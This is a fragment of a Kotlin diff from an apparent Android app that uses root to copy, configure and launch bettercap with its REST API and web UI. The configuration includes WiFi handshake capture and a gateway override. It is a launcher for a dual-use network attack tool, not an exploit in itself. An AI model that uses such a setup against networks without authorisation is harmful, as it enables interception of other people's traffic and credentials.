+            "set zerogod.advertise.certificate /data/local/tmp/bettercap-zerogod.cert.pem\n" +
+            "set zerogod.advertise.key /data/local/tmp/bettercap-zerogod.key.pem\n" +
+            "set wifi.handshakes.file /data/local/tmp/bettercap-wifi-handshakes.pcap\n" +
+            "api.rest on\n" +
+            "http.server on\n"
+        )
+
+        val cmd = "pkill -9 -x bettercap 2>/dev/null || true; " +
+                "sleep 2; " +
+                "mkdir -p /data/local/tmp/home /data/local/tmp/caplets /data/local/tmp/ui 2>/dev/null || true; " +
+                "rm -f /data/local/tmp/bettercap 2>/dev/null || true; " +
+                "rm -rf /data/local/tmp/ui 2>/dev/null || true; " +
+                "cp ${cacheBin.absolutePath} /data/local/tmp/bettercap && " +
+                "chmod 700 /data/local/tmp/bettercap && " +
+                "cp -r ${cacheUi.absolutePath} /data/local/tmp/ui && " +
+                "chmod -R 755 /data/local/tmp/ui && " +
+                "cp ${caplet.absolutePath} /data/local/tmp/bettercap-ui.cap && " +
+                "cd /data/local/tmp && " +
+                "export HOME=/data/local/tmp/home && " +
+                "/data/local/tmp/bettercap -version || { echo EXEC_FAIL; exit 1; }; " +
+                "GW=\$(ip route 2>/dev/null | awk '/^default/ {print \$3; exit}'); " +
+                "[ -z \"\$GW\" ] && GW=192.168.1.1; " +
+                "echo \"gateway=\$GW\" > /data/local/tmp/bettercap.log; " +
+                "( /data/local/tmp/bettercap -no-history -caplets-path /data/local/tmp/caplets -gateway-override \$GW -caplet /data/local/tmp/bettercap-ui.cap >> /data/local/tmp/bettercap.log 2>&1 < /dev/null & ) && " +
+                "echo started"
+
+        val res = trySuCommand(cmd)
+        Log.i(TAG, "asset=$assetName suRes ok=${res.ok} bin=${res.binary} exit=${res.exit} output=${res.output}")
+        if (!res.ok) {
+            lastStartupError = "su falhou (bin=${res.binary}, exit=${res.exit}): ${res.output.trim()}"
+            return false
+        }
+        if (!res.output.contains("started")) {
+            lastStartupError = "comando nao retornou 'started': ${res.output.trim()}"
+            return false
+        }
+        return true
+    }
+
+    private fun waitForPort(port: Int, timeoutMs: Long): Boolean {
+        val deadline = System.currentTimeMillis() + timeoutMs
+        while (System.currentTimeMillis() < deadline) {
+            try {
+                Socket("127.0.0.1", port).use { return true }
+            } catch (_: Exception) { Thread.sleep(250) }
+        }
+        return false
+    }
+}
